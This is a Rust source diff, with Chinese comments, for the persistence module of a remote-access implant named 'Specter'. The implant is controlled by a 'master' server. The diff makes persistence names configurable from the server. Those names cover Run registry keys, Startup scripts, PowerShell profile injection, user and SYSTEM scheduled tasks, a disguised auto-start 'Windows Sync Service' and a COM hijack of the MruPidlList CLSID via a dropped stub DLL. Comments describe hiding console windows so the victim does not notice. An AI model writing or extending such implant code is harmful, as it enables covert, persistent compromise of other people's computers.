@@ -46,46 +46,57 @@ impl TryFrom<u32> for SpecterPersistMethod {
     }
 }
 
-pub(super) const SPECTER_PERSIST_MARKER: &str = "# win-sync:managed";
-#[cfg(any(windows, test))]
-pub(super) const SPECTER_RUN_VALUE_NAME: &str = "WinSync";
-#[cfg(any(windows, test))]
-pub(super) const SPECTER_STARTUP_FILE_NAME: &str = "WinSync.cmd";
+/// 仅测试构建使用的缺省 PowerShell profile 标记。
+#[cfg(test)]
+pub(super) const DEFAULT_PS_MARKER: &str = "# win-sync:managed";
+/// 仅测试构建使用的缺省 Run 值名。
+#[cfg(test)]
+pub(super) const DEFAULT_RUN_VALUE_NAME: &str = "WinSync";
+/// 仅测试构建使用的缺省启动脚本名。
+#[cfg(test)]
+pub(super) const DEFAULT_STARTUP_FILE_NAME: &str = "WinSync.cmd";
 
 /// 当前用户计划任务的名称：`schtasks /tn` 与「任务计划程序」里看到的是同一个值。
-const SPECTER_SCHEDULED_TASK_NAME: &str = "WinSync";
+#[cfg(test)]
+const DEFAULT_TASK_USER_NAME: &str = "WinSync";
 
 /// SYSTEM 计划任务的名称：必须和当前用户任务分开。
 /// 两个作用域在任务计划程序里都落在同一个根目录，同名就是互相覆盖；
 /// 分开命名后两种持久化可以同时存在，卸载也各删各的。
-const SPECTER_SYSTEM_SCHEDULED_TASK_NAME: &str = "WinSyncSystem";
+#[cfg(test)]
+const DEFAULT_TASK_SYSTEM_NAME: &str = "WinSyncSystem";
 
 /// 按触发器作用域取任务名；安装、删除、回传文案共用这一份映射，避免三处手写不一致。
-fn scheduled_task_name(scope: ScheduledTaskScope) -> &'static str {
+fn scheduled_task_name(scope: ScheduledTaskScope) -> String {
     match scope {
-        ScheduledTaskScope::CurrentUser => SPECTER_SCHEDULED_TASK_NAME,
-        ScheduledTaskScope::System => SPECTER_SYSTEM_SCHEDULED_TASK_NAME,
+        ScheduledTaskScope::CurrentUser => names().task_user,
+        ScheduledTaskScope::System => names().task_system,
     }
 }
 
 /// Windows 服务短名：SCM 内部标识，创建后不能改，删除也必须用同一个名字。
-const SPECTER_SERVICE_NAME: &str = "WinSync";
+#[cfg(test)]
+const DEFAULT_SERVICE_NAME: &str = "WinSync";
 
 /// Windows 服务显示名：services.msc 里给人看的名字，和短名分开便于操作员辨认。
-const SPECTER_SERVICE_DISPLAY_NAME: &str = "Windows Sync Service";
+#[cfg(test)]
+const DEFAULT_SERVICE_DISPLAY_NAME: &str = "Windows Sync Service";
 
 /// 被覆盖的 COM 类 id：`{42aedc87-2188-41fd-b9a3-0c966feabec1}`（MruPidlList）。
 /// Explorer 在用户登录后会创建该对象，因此 HKCU 下的同名 CLSID 覆盖会在登录后生效。
-const COM_HIJACK_CLSID: &str = "{42aedc87-2188-41fd-b9a3-0c966feabec1}";
+#[cfg(test)]
+const DEFAULT_COM_CLSID: &str = "{42aedc87-2188-41fd-b9a3-0c966feabec1}";
 
 // COM stub DLL 由 master 在安装 COM 劫持时随 Persist 指令下发（不再内嵌在 agent 中）。
 // 源在 `agent/specter/com-stub`；master 侧资产在 `app/assets/com_stub.dll`。
 
 /// stub DLL 落盘文件名。`InprocServer32` 只能指向 DLL，这是 COM 规范，不能改成 exe。
-pub(super) const COM_STUB_DLL_FILE_NAME: &str = "winstub.dll";
+#[cfg(test)]
+pub(super) const DEFAULT_STUB_DLL_NAME: &str = "winstub.dll";
 
 /// stub 读取的配置文件：第一行非注释内容是完整载荷命令行。
-pub(super) const COM_STUB_INI_FILE_NAME: &str = "com_stub.ini";
+#[cfg(test)]
+pub(super) const DEFAULT_STUB_INI_NAME: &str = "com_stub.ini";
 
 /// 启动外部命令时不弹黑窗的进程创建标志（Win32 Process Creation Flags 的 `CREATE_NO_WINDOW`）。
 /// 不设置的话 schtasks.exe 会闪一下控制台，等于告诉用户「有人在本机动手」。
@@ -94,8 +105,187 @@ const CREATE_NO_WINDOW: u32 = 0x0800_0000;
 
 /// 历史 `.sct` 文件名：旧版把 COM 劫持指到 scriptlet，现已改走 stub DLL，
 /// 该常量只用于卸载时清理老机器上的残留文件。
-#[cfg(any(windows, test))]
-pub(super) const SPECTER_COM_SCRIPTLET_FILE_NAME: &str = "WinSync.sct";
+#[cfg(test)]
+pub(super) const DEFAULT_SCT_NAME: &str = "WinSync.sct";
+
+/// 缺省数据目录名（master 未下发 data_dir 时使用）。
+#[cfg(test)]
+const DEFAULT_DATA_DIR: &str = "WinSync";
+
+/// 每次持久化操作由 master 通过 TLV spec 下发的名称集合（缺省 = 现有常量）。
+#[derive(Clone, Debug)]
+pub(super) struct PersistNames {
+    run_value: String,
+    startup_file: String,
+    ps_marker: String,
+    task_user: String,
+    task_system: String,
+    service_name: String,
+    service_display: String,
+    data_dir: String,
+    sct_name: String,
+    stub_dll_name: String,
+    stub_ini_name: String,
+    com_clsid: String,
+}
+
+/// 仅测试构造缺少活跃 spec 时的基准名称；生产构建必须由 master 下发。
+#[cfg(test)]
+impl Default for PersistNames {
+    fn default() -> Self {
+        Self {
+            run_value: DEFAULT_RUN_VALUE_NAME.to_owned(),
+            startup_file: DEFAULT_STARTUP_FILE_NAME.to_owned(),
+            ps_marker: DEFAULT_PS_MARKER.to_owned(),
+            task_user: DEFAULT_TASK_USER_NAME.to_owned(),
+            task_system: DEFAULT_TASK_SYSTEM_NAME.to_owned(),
+            service_name: DEFAULT_SERVICE_NAME.to_owned(),
+            service_display: DEFAULT_SERVICE_DISPLAY_NAME.to_owned(),
+            data_dir: DEFAULT_DATA_DIR.to_owned(),
+            sct_name: DEFAULT_SCT_NAME.to_owned(),
+            stub_dll_name: DEFAULT_STUB_DLL_NAME.to_owned(),
+            stub_ini_name: DEFAULT_STUB_INI_NAME.to_owned(),
+            com_clsid: DEFAULT_COM_CLSID.to_owned(),
+        }
+    }
+}
+
+std::thread_local! {
+    static ACTIVE_PERSIST_NAMES: std::cell::RefCell<Option<PersistNames>> =
+        const { std::cell::RefCell::new(None) };
+}
+
+fn names() -> PersistNames {
+    if let Some(names) = ACTIVE_PERSIST_NAMES.with(|cell| cell.borrow().clone()) {
+        return names;
+    }
+    #[cfg(test)]
+    {
+        PersistNames::default()
+    }
+    #[cfg(not(test))]
+    {
+        panic!("persistence name spec not installed")
+    }
+}
+
+/// 当前持久化操作使用的名称集合；作用域结束恢复进入前的值。
+pub(super) struct PersistNamesGuard {
+    /// 进入本次作用域之前的名称集合，供嵌套调用结束后恢复。
+    previous: Option<PersistNames>,
+}
+
+impl Drop for PersistNamesGuard {
+    fn drop(&mut self) {
+        let previous = self.previous.take();
+        ACTIVE_PERSIST_NAMES.with(|cell| *cell.borrow_mut() = previous);
+    }
+}
+
+/// 安装本次操作的名称集合（仅在当前线程生效）。
+pub(super) fn install_persist_names(value: PersistNames) -> PersistNamesGuard {
+    let previous = ACTIVE_PERSIST_NAMES.with(|cell| cell.borrow_mut().replace(value));
+    PersistNamesGuard { previous }
+}
+
+/// TLV spec magic（`CommandPersist` / `CommandUninstall` 尾部 blob 的开头）。
+pub(super) const PERSIST_SPEC_MAGIC: &[u8; 4] = b"PSP1";
+
+/// 当前 TLV spec 版本；未知版本按无效 spec 处理，不回退默认名称。
+pub(super) const PERSIST_SPEC_VERSION: u8 = 1;
+
+/// TLV tag：注册表 Run 值名。
+pub(super) const PERSIST_TAG_RUN_VALUE: u8 = 1;
+/// TLV tag：启动目录脚本文件名。
+pub(super) const PERSIST_TAG_STARTUP_FILE: u8 = 2;
+/// TLV tag：PowerShell profile 标记。
+pub(super) const PERSIST_TAG_PS_MARKER: u8 = 3;
+/// TLV tag：当前用户计划任务名。
+pub(super) const PERSIST_TAG_TASK_USER: u8 = 4;
+/// TLV tag：SYSTEM 计划任务名。
+pub(super) const PERSIST_TAG_TASK_SYSTEM: u8 = 5;
+/// TLV tag：服务短名。
+pub(super) const PERSIST_TAG_SERVICE_NAME: u8 = 6;
+/// TLV tag：服务显示名。
+pub(super) const PERSIST_TAG_SERVICE_DISPLAY: u8 = 7;
+/// TLV tag：`%LOCALAPPDATA%` 下的数据目录名。
+pub(super) const PERSIST_TAG_DATA_DIR: u8 = 8;
+/// TLV tag：历史 `.sct` 清理文件名。
+pub(super) const PERSIST_TAG_SCT_NAME: u8 = 9;
+/// TLV tag：COM stub DLL 文件名。
+pub(super) const PERSIST_TAG_STUB_DLL_NAME: u8 = 10;
+/// TLV tag：COM stub INI 文件名。
+pub(super) const PERSIST_TAG_STUB_INI_NAME: u8 = 11;
+/// TLV tag：COM 劫持 CLSID。
+pub(super) const PERSIST_TAG_COM_CLSID: u8 = 12;
+
+/// 解析 `PSP1` TLV：`[magic 4][version 1][tag u8][len u16 LE][utf8]*`。
+pub(super) fn parse_persist_names(blob: &[u8]) -> Option<PersistNames> {
+    if !blob.starts_with(&PERSIST_SPEC_MAGIC[..])
+        || blob.get(4).copied() != Some(PERSIST_SPEC_VERSION)
+    {
+        return None;
+    }
+    let mut spec = PersistNames {
+        run_value: String::new(),
+        startup_file: String::new(),
+        ps_marker: String::new(),
+        task_user: String::new(),
+        task_system: String::new(),
+        service_name: String::new(),
+        service_display: String::new(),
+        data_dir: String::new(),
+        sct_name: String::new(),
+        stub_dll_name: String::new(),
+        stub_ini_name: String::new(),
+        com_clsid: String::new(),
+    };
+    let mut offset = 5usize; // 4 magic + 1 version
+    while offset + 3 <= blob.len() {
+        let tag = blob[offset];
+        let len = u16::from_le_bytes([blob[offset + 1], blob[offset + 2]]) as usize;
+        offset += 3;
+        if offset + len > blob.len() {
+            break;
+        }
+        let Ok(text) = std::str::from_utf8(&blob[offset..offset + len]) else {
+            break;
+        };
+        match tag {
+            PERSIST_TAG_RUN_VALUE => spec.run_value = text.to_owned(),
+            PERSIST_TAG_STARTUP_FILE => spec.startup_file = text.to_owned(),
+            PERSIST_TAG_PS_MARKER => spec.ps_marker = text.to_owned(),
+            PERSIST_TAG_TASK_USER => spec.task_user = text.to_owned(),
+            PERSIST_TAG_TASK_SYSTEM => spec.task_system = text.to_owned(),
+            PERSIST_TAG_SERVICE_NAME => spec.service_name = text.to_owned(),
+            PERSIST_TAG_SERVICE_DISPLAY => spec.service_display = text.to_owned(),
+            PERSIST_TAG_DATA_DIR => spec.data_dir = text.to_owned(),
+            PERSIST_TAG_SCT_NAME => spec.sct_name = text.to_owned(),
+            PERSIST_TAG_STUB_DLL_NAME => spec.stub_dll_name = text.to_owned(),
+            PERSIST_TAG_STUB_INI_NAME => spec.stub_ini_name = text.to_owned(),
+            PERSIST_TAG_COM_CLSID => spec.com_clsid = text.to_owned(),
+            _ => {}
+        }
+        offset += len;
+    }
+    let complete = [
+        &spec.run_value,
+        &spec.startup_file,
+        &spec.ps_marker,
+        &spec.task_user,
+        &spec.task_system,
+        &spec.service_name,
+        &spec.service_display,
+        &spec.data_dir,
+        &spec.sct_name,
+        &spec.stub_dll_name,
+        &spec.stub_ini_name,
+        &spec.com_clsid,
+    ]
+    .iter()
+    .all(|value| !value.is_empty());
+    complete.then_some(spec)
+}
 
 /// SCM 的 `DELETE` 访问位（WinNT.h 的 `DELETE` = 0x00010000）。
 /// windows-sys 的 Services 模块没有导出这个常量，因此在这里显式定义并注释出处。
@@ -196,21 +386,54 @@ pub(super) fn handle_persist(payload: &[u8]) -> DispatchResult {
         PhantomPersistOp::Remove => String::new(),
     };
 
-    // COM 劫持（method 7）安装：master 在 command 之后追加 `[len u32][stub dll bytes]`。
-    let com_stub: Vec<u8> = if matches!(method, SpecterPersistMethod::ComHijack)
-        && matches!(op, PhantomPersistOp::Install)
-    {
-        match parse_bytes_le(payload, &mut offset) {
-            Ok(bytes) if !bytes.is_empty() => bytes,
-            _ => {
-                return error_output_response(
-                    "COM hijack install missing stub DLL (expected from master)",
-                );
+    // master 可在 command 之后追加 `[len u32][PSP1 TLV spec]`（安装/卸载都可带）；
+    // COM 劫持安装再追加 `[len u32][stub dll]`。旧版不带 spec 时继续使用默认名称。
+    let mut active_names = None;
+    let mut com_stub = Vec::new();
+    match op {
+        PhantomPersistOp::Install => {
+            if let Ok(first) = parse_bytes_le(payload, &mut offset) {
+                if first.starts_with(&PERSIST_SPEC_MAGIC[..]) {
+                    let Some(parsed) = parse_persist_names(&first) else {
+                        return error_output_response("invalid persistence name spec");
+                    };
+                    active_names = Some(parsed);
+                    if matches!(method, SpecterPersistMethod::ComHijack)
+                        && let Ok(stub) = parse_bytes_le(payload, &mut offset)
+                    {
+                        com_stub = stub;
+                    }
+                } else if matches!(method, SpecterPersistMethod::ComHijack) {
+                    // 旧格式：command 之后直接就是 stub DLL。
+                    com_stub = first;
+                }
             }
         }
-    } else {
-        Vec::new()
+        PhantomPersistOp::Remove => {
+            if let Ok(first) = parse_bytes_le(payload, &mut offset)
+                && first.starts_with(&PERSIST_SPEC_MAGIC[..])
+            {
+                let Some(parsed) = parse_persist_names(&first) else {
+                    return error_output_response("invalid persistence name spec");
+                };
+                active_names = Some(parsed);
+            }
+        }
+    }
+    if matches!(method, SpecterPersistMethod::ComHijack)
+        && matches!(op, PhantomPersistOp::Install)
+        && com_stub.is_empty()
+    {
+        return error_output_response("COM hijack install missing stub DLL (expected from master)");
+    }
+
+    // spec 只在本次调用期间生效，返回前由 guard 恢复，避免名称泄漏到后续任务。
+    let Some(names) = active_names else {
+        return error_output_response(
+            "CommandPersist missing persistence name spec (expected from master)",
+        );
     };
+    let _names_guard = install_persist_names(names);
 
     let result = match method {
         SpecterPersistMethod::RegistryRunKey => persist_registry_run_key(op, &command),
@@ -281,10 +504,12 @@ pub(super) fn persist_powershell_profile(
     op: PhantomPersistOp,
     command: &str,
 ) -> Result<String, String> {
+    let current_names = names();
+    let ps_marker = current_names.ps_marker.as_str();
     let paths = persist_paths()?;
     let profile_path = paths.powershell_profile;
-    let begin_marker = format!("# BEGIN {SPECTER_PERSIST_MARKER}");
-    let end_marker = format!("# END {SPECTER_PERSIST_MARKER}");
+    let begin_marker = format!("# BEGIN {ps_marker}");
+    let end_marker = format!("# END {ps_marker}");
 
     let existing = read_existing_text(&profile_path)?.unwrap_or_default();
 
@@ -390,6 +615,12 @@ pub(super) fn write_text_file(path: &Path, contents: &str) -> Result<(), String>
 }
 
 fn persist_paths() -> Result<PersistPaths, String> {
+    let current_names = names();
+    let run_value = current_names.run_value.as_str();
+    let startup_file = current_names.startup_file.as_str();
+    let sct_name = current_names.sct_name.as_str();
+    let stub_dll_name = current_names.stub_dll_name.as_str();
+    let stub_ini_name = current_names.stub_ini_name.as_str();
     #[cfg(test)]
     if let Some(paths) = test_persist_paths_override() {
         return Ok(paths);
@@ -403,27 +634,27 @@ fn persist_paths() -> Result<PersistPaths, String> {
 
         let startup_script = PathBuf::from(&appdata)
             .join("Microsoft\\Windows\\Start Menu\\Programs\\Startup")
-            .join(SPECTER_STARTUP_FILE_NAME);
+            .join(startup_file);
         let powershell_profile = PathBuf::from(&userprofile)
             .join("Documents\\WindowsPowerShell\\Microsoft.PowerShell_profile.ps1");
         // COM 劫持只写 HKCU，影响范围仅限当前用户，脚本文件放用户本地目录即可，不需要管理员。
         let localappdata = std::env::var_os("LOCALAPPDATA")
             .map(PathBuf::from)
             .unwrap_or_else(|| PathBuf::from(&userprofile).join("AppData\\Local"));
-        let data_dir = localappdata.join("WinSync");
+        let data_dir = localappdata.join(&names().data_dir);
 
         Ok(PersistPaths {
             registry_run_value: PathBuf::from(format!(
-                "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\{SPECTER_RUN_VALUE_NAME}"
+                "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\{run_value}"
             )),
             startup_script,
             powershell_profile,
             #[cfg(any(windows, test))]
-            com_scriptlet: data_dir.join(SPECTER_COM_SCRIPTLET_FILE_NAME),
+            com_scriptlet: data_dir.join(sct_name),
             #[cfg(any(windows, test))]
-            com_stub_dll: data_dir.join(COM_STUB_DLL_FILE_NAME),
+            com_stub_dll: data_dir.join(stub_dll_name),
             #[cfg(any(windows, test))]
-            com_stub_ini: data_dir.join(COM_STUB_INI_FILE_NAME),
+            com_stub_ini: data_dir.join(stub_ini_name),
             #[cfg(test)]
             scheduled_task_stub: data_dir.join("schtasks.stub"),
             #[cfg(test)]
@@ -442,6 +673,8 @@ fn persist_paths() -> Result<PersistPaths, String> {
 #[cfg(windows)]
 #[allow(unsafe_code)]
 fn persist_registry_run_key_impl(op: PhantomPersistOp, command: &str) -> Result<String, String> {
+    let current_names = names();
+    let run_value = current_names.run_value.as_str();
     // Tests redirect persistence into a temporary directory (see `TestPersistGuard`).
     // Honour that override so the suite never touches the real `HKCU\...\Run` key,
     // which requires write access and would leak state across runs.
@@ -459,7 +692,7 @@ fn persist_registry_run_key_impl(op: PhantomPersistOp, command: &str) -> Result<
 
     let subkey: Vec<u16> =
         "Software\\Microsoft\\Windows\\CurrentVersion\\Run\0".encode_utf16().collect();
-    let value_name: Vec<u16> = format!("{SPECTER_RUN_VALUE_NAME}\0").encode_utf16().collect();
+    let value_name: Vec<u16> = format!("{run_value}\0").encode_utf16().collect();
 
     let mut key: HKEY = core::ptr::null_mut();
     let status = unsafe {
@@ -813,30 +1046,35 @@ fn persist_service_stub(
     op: PhantomPersistOp,
     command: &str,
 ) -> Result<String, String> {
+    let current_names = names();
+    let service_name = current_names.service_name.as_str();
     // 替身里「服务已注册」就等于 stub 文件存在。删除前先判存在性，
     // 空库上重复卸载要像真实 OpenServiceW 一样报 not found，不能假装成功。
     if matches!(op, PhantomPersistOp::Remove) {
         if !stub_path.exists() {
-            return Ok(format!("service persistence not found: {SPECTER_SERVICE_NAME}"));
+            return Ok(format!("service persistence not found: {service_name}"));
         }
         std::fs::remove_file(stub_path)
             .map_err(|e| format!("remove {}: {e}", stub_path.display()))?;
         return Ok(format!(
-            "service persistence removed: {SPECTER_SERVICE_NAME} ({})",
+            "service persistence removed: {service_name} ({})",
             stub_path.display()
         ));
     }
 
-    // 这里必须真插值：早先写成 `{{SPECTER_SERVICE_NAME}}`，落盘的是字面量，
+    // 这里必须真插值：早先写成 `{{service_name}}`，落盘的是字面量，
     // 从 stub 根本看不出实际服务名，测试也抓不到。
-    let record = format!("install\n{SPECTER_SERVICE_NAME}\n{command}");
+    let record = format!("install\n{service_name}\n{command}");
     write_text_file(stub_path, &record)?;
-    Ok(format!("service persistence installed as {SPECTER_SERVICE_NAME} ({})", stub_path.display()))
+    Ok(format!("service persistence installed as {service_name} ({})", stub_path.display()))
 }
 
 #[cfg(windows)]
 #[allow(unsafe_code)]
 fn persist_service_impl(op: PhantomPersistOp, command: &str) -> Result<String, String> {
+    let current_names = names();
+    let service_name = current_names.service_name.as_str();
+    let service_display = current_names.service_display.as_str();
     #[cfg(test)]
     if let Some(paths) = test_persist_paths_override() {
         return persist_service_stub(&paths.service_stub, op, command);
@@ -852,9 +1090,8 @@ fn persist_service_impl(op: PhantomPersistOp, command: &str) -> Result<String, S
         SERVICE_CHANGE_CONFIG, SERVICE_ERROR_IGNORE, SERVICE_NO_CHANGE, SERVICE_WIN32_OWN_PROCESS,
     };
 
-    let service_name: Vec<u16> = format!("{SPECTER_SERVICE_NAME}\0").encode_utf16().collect();
-    let display_name: Vec<u16> =
-        format!("{SPECTER_SERVICE_DISPLAY_NAME}\0").encode_utf16().collect();
+    let service_name_wide: Vec<u16> = format!("{service_name}\0").encode_utf16().collect();
+    let display_name_wide: Vec<u16> = format!("{service_display}\0").encode_utf16().collect();
     let binary_path: Vec<u16> = format!("{command}\0").encode_utf16().collect();
 
     // SAFETY: OpenSCManagerW 只读入常量指针并返回句柄；失败返回 null，下方已判空。
@@ -872,8 +1109,8 @@ fn persist_service_impl(op: PhantomPersistOp, command: &str) -> Result<String, S
                 let handle = unsafe {
                     CreateServiceW(
                         scm,
-                        service_name.as_ptr(),
-                        display_name.as_ptr(),
+                        service_name_wide.as_ptr(),
+                        display_name_wide.as_ptr(),
                         SERVICE_ALL_ACCESS,
                         SERVICE_WIN32_OWN_PROCESS,
                         SERVICE_AUTO_START,
@@ -889,7 +1126,7 @@ fn persist_service_impl(op: PhantomPersistOp, command: &str) -> Result<String, S
                 if !handle.is_null() {
                     // SAFETY: handle 由 CreateServiceW 返回，关闭后不再使用。
                     unsafe { CloseServiceHandle(handle) };
-                    return Ok(format!("service persistence installed as {SPECTER_SERVICE_NAME}"));
+                    return Ok(format!("service persistence installed as {service_name}"));
                 }
                 // SAFETY: GetLastError 无参数、无副作用。
                 let error = unsafe { GetLastError() };
@@ -899,7 +1136,7 @@ fn persist_service_impl(op: PhantomPersistOp, command: &str) -> Result<String, S
                 // 服务已经存在：改写二进制路径，避免重复安装后仍跑旧载荷。
                 // SAFETY: 同上，句柄判空后才使用。
                 let existing =
-                    unsafe { OpenServiceW(scm, service_name.as_ptr(), SERVICE_CHANGE_CONFIG) };
+                    unsafe { OpenServiceW(scm, service_name_wide.as_ptr(), SERVICE_CHANGE_CONFIG) };
                 if existing.is_null() {
                     // SAFETY: GetLastError 无参数、无副作用。
                     let error = unsafe { GetLastError() };
@@ -918,7 +1155,7 @@ fn persist_service_impl(op: PhantomPersistOp, command: &str) -> Result<String, S
                         ptr::null(),
                         ptr::null(),
                         ptr::null(),
-                        display_name.as_ptr(),
+                        display_name_wide.as_ptr(),
                     )
                 };
                 // SAFETY: 句柄用完即关，之后不再解引用。
@@ -928,19 +1165,17 @@ fn persist_service_impl(op: PhantomPersistOp, command: &str) -> Result<String, S
                     let error = unsafe { GetLastError() };
                     return Err(format!("ChangeServiceConfigW failed with {error}"));
                 }
-                Ok(format!("service persistence updated as {SPECTER_SERVICE_NAME}"))
+                Ok(format!("service persistence updated as {service_name}"))
             }
             PhantomPersistOp::Remove => {
                 // SAFETY: 句柄判空后才使用。
                 let handle =
-                    unsafe { OpenServiceW(scm, service_name.as_ptr(), SERVICE_DELETE_ACCESS) };
+                    unsafe { OpenServiceW(scm, service_name_wide.as_ptr(), SERVICE_DELETE_ACCESS) };
                 if handle.is_null() {
                     // SAFETY: GetLastError 无参数、无副作用。
                     let error = unsafe { GetLastError() };
                     if error == ERROR_SERVICE_DOES_NOT_EXIST {
-                        return Ok(format!(
-                            "service persistence not found: {SPECTER_SERVICE_NAME}"
-                        ));
+                        return Ok(format!("service persistence not found: {service_name}"));
                     }
                     return Err(format!("OpenServiceW(delete) failed with {error}"));
                 }
@@ -953,7 +1188,7 @@ fn persist_service_impl(op: PhantomPersistOp, command: &str) -> Result<String, S
                     let error = unsafe { GetLastError() };
                     return Err(format!("DeleteService failed with {error}"));
                 }
-                Ok(format!("service persistence removed: {SPECTER_SERVICE_NAME}"))
+                Ok(format!("service persistence removed: {service_name}"))
             }
         }
     })();
@@ -997,7 +1232,7 @@ fn com_stub_ini_contents(command: &str) -> Result<String, String> {
     if !Path::new(program).is_absolute() {
         return Err(format!("COM hijack stub requires an absolute payload path, got `{command}`"));
     }
-    Ok(format!("# WinSync COM stub：第一行非注释内容会被当命令行启动\n{command}\n"))
+    Ok(format!("# first non-comment line is the command line\n{command}\n"))
 }
 
 /// 测试替身：把 stub DLL / ini / 记录文件写进临时目录，绝不碰真实注册表。
@@ -1011,6 +1246,8 @@ fn persist_com_hijack_stub(
     command: &str,
     stub_dll: &[u8],
 ) -> Result<String, String> {
+    let current_names = names();
+    let com_clsid = current_names.com_clsid.as_str();
     match op {
         PhantomPersistOp::Install => {
             let ini_contents = com_stub_ini_contents(command)?;
@@ -1022,7 +1259,7 @@ fn persist_com_hijack_stub(
                 .map_err(|e| format!("write {}: {e}", dll_path.display()))?;
             write_text_file(ini_path, &ini_contents)?;
             let record = format!(
-                "CLSID={COM_HIJACK_CLSID}\n\
+                "CLSID={com_clsid}\n\
 InprocServer32={}\n\
 ThreadingModel=Both",
                 dll_path.display()
@@ -1135,6 +1372,8 @@ fn persist_com_hijack_impl(
     command: &str,
     stub_dll: &[u8],
 ) -> Result<String, String> {
+    let current_names = names();
+    let com_clsid = current_names.com_clsid.as_str();
     #[cfg(test)]
     if let Some(paths) = test_persist_paths_override() {
         return persist_com_hijack_stub(
@@ -1151,7 +1390,7 @@ fn persist_com_hijack_impl(
     use windows_sys::Win32::System::Registry::HKEY_CURRENT_USER;
 
     let paths = persist_paths()?;
-    let clsid_key = format!("Software\\Classes\\CLSID\\{COM_HIJACK_CLSID}");
+    let clsid_key = format!("Software\\Classes\\CLSID\\{com_clsid}");
 
     match op {
         PhantomPersistOp::Install => {
@@ -1254,17 +1493,23 @@ pub(super) struct TestPersistGuard {
 #[cfg(test)]
 impl TestPersistGuard {
     pub(super) fn install(base: &Path) -> Self {
+        let current_names = names();
+        let run_value = current_names.run_value.as_str();
+        let startup_file = current_names.startup_file.as_str();
+        let sct_name = current_names.sct_name.as_str();
+        let stub_dll_name = current_names.stub_dll_name.as_str();
+        let stub_ini_name = current_names.stub_ini_name.as_str();
         let lock = TEST_PERSIST_LOCK
             .get_or_init(|| std::sync::Mutex::new(()))
             .lock()
             .expect("test persist lock poisoned");
         let paths = PersistPaths {
-            registry_run_value: base.join("registry").join(SPECTER_RUN_VALUE_NAME),
-            startup_script: base.join("startup").join(SPECTER_STARTUP_FILE_NAME),
+            registry_run_value: base.join("registry").join(run_value),
+            startup_script: base.join("startup").join(startup_file),
             powershell_profile: base.join("powershell").join("Microsoft.PowerShell_profile.ps1"),
-            com_scriptlet: base.join("com").join(SPECTER_COM_SCRIPTLET_FILE_NAME),
-            com_stub_dll: base.join("com").join(COM_STUB_DLL_FILE_NAME),
-            com_stub_ini: base.join("com").join(COM_STUB_INI_FILE_NAME),
+            com_scriptlet: base.join("com").join(sct_name),
+            com_stub_dll: base.join("com").join(stub_dll_name),
+            com_stub_ini: base.join("com").join(stub_ini_name),
             scheduled_task_stub: base.join("schtasks.stub"),
             service_stub: base.join("service.stub"),
             com_hijack_stub: base.join("com_hijack.stub"),
@@ -1284,5 +1529,70 @@ impl Drop for TestPersistGuard {
             .get_or_init(|| std::sync::Mutex::new(None))
             .lock()
             .expect("test persist paths mutex poisoned") = None;
+    }
+}
+
+#[cfg(test)]
+mod name_spec_tests {
+    use super::*;
+
+    /// 构造测试用 TLV spec。
+    fn spec(fields: &[(u8, &str)]) -> Vec<u8> {
+        let mut blob = PERSIST_SPEC_MAGIC.to_vec();
+        blob.push(PERSIST_SPEC_VERSION);
+        for (tag, value) in fields {
+            let len = u16::try_from(value.len()).expect("test value fits u16");
+            blob.push(*tag);
+            blob.extend_from_slice(&len.to_le_bytes());
+            blob.extend_from_slice(value.as_bytes());
+        }
+        blob
+    }
+
+    #[test]
+    fn parse_applies_every_tlv_tag() {
+        let blob = spec(&[
+            (PERSIST_TAG_RUN_VALUE, "run"),
+            (PERSIST_TAG_STARTUP_FILE, "startup.cmd"),
+            (PERSIST_TAG_PS_MARKER, "# marker"),
+            (PERSIST_TAG_TASK_USER, "task-user"),
+            (PERSIST_TAG_TASK_SYSTEM, "task-system"),
+            (PERSIST_TAG_SERVICE_NAME, "service"),
+            (PERSIST_TAG_SERVICE_DISPLAY, "Display Service"),
+            (PERSIST_TAG_DATA_DIR, "data"),
+            (PERSIST_TAG_SCT_NAME, "legacy.sct"),
+            (PERSIST_TAG_STUB_DLL_NAME, "stub.dll"),
+            (PERSIST_TAG_STUB_INI_NAME, "stub.ini"),
+            (PERSIST_TAG_COM_CLSID, "{test-clsid}"),
+        ]);
+        let parsed = parse_persist_names(&blob).expect("valid spec");
+        assert_eq!(parsed.run_value, "run");
+        assert_eq!(parsed.startup_file, "startup.cmd");
+        assert_eq!(parsed.ps_marker, "# marker");
+        assert_eq!(parsed.task_user, "task-user");
+        assert_eq!(parsed.task_system, "task-system");
+        assert_eq!(parsed.service_name, "service");
+        assert_eq!(parsed.service_display, "Display Service");
+        assert_eq!(parsed.data_dir, "data");
+        assert_eq!(parsed.sct_name, "legacy.sct");
+        assert_eq!(parsed.stub_dll_name, "stub.dll");
+        assert_eq!(parsed.stub_ini_name, "stub.ini");
+        assert_eq!(parsed.com_clsid, "{test-clsid}");
+    }
+
+    #[test]
+    fn unknown_version_is_rejected_instead_of_falling_back() {
+        let mut blob = spec(&[(PERSIST_TAG_RUN_VALUE, "run")]);
+        blob[4] = PERSIST_SPEC_VERSION.wrapping_add(1);
+        assert!(parse_persist_names(&blob).is_none());
+    }
+
+    #[test]
+    fn incomplete_spec_is_rejected() {
+        assert!(parse_persist_names(&spec(&[])).is_none());
+        assert!(
+            parse_persist_names(&spec(&[(PERSIST_TAG_RUN_VALUE, "run")])).is_none(),
+            "缺少其余字段时不能静默回退到默认名称"
+        );
     }
 }
